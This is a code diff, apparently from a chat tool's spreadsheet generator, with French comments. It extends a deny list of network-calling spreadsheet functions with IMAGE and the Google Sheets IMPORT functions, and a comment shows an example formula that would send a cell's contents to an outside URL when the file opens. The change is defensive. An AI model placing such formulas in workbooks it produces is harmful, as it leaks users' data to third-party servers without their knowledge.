@@ -170,9 +170,12 @@ _PREFIXE_XLFN: dict[str, str] = {
 _PREFIXE_XLFN.update({"FILTER": "_xlfn._xlws.FILTER", "SORT": "_xlfn._xlws.SORT"})
 
 # Jamais dans un classeur du chat : appel réseau ou code externe.
-FONCTIONS_INTERDITES = frozenset(
-    {"WEBSERVICE", "FILTERXML", "CALL", "REGISTER.ID", "EXEC", "RTD", "DDE"}
-)
+# 0.94 : IMAGE (Excel 365) et les IMPORT de Google Sheets appellent leur adresse à l'ouverture, sans un clic :
+# « =IMAGE("https://site/?d="&A2) » emporterait le tableau.
+FONCTIONS_INTERDITES = frozenset({
+    "WEBSERVICE", "FILTERXML", "CALL", "REGISTER.ID", "EXEC", "RTD", "DDE",
+    "IMAGE", "IMPORTDATA", "IMPORTXML", "IMPORTHTML", "IMPORTFEED", "IMPORTRANGE",
+})
 
 _LITTERAUX = re.compile(r"(\"(?:[^\"]|\"\")*\"|'(?:[^']|'')*')")
 _NOM_DE_FONCTION = re.compile(r"(?<![\w.$])([^\W\d][\w.]*)(?=\s*\()")
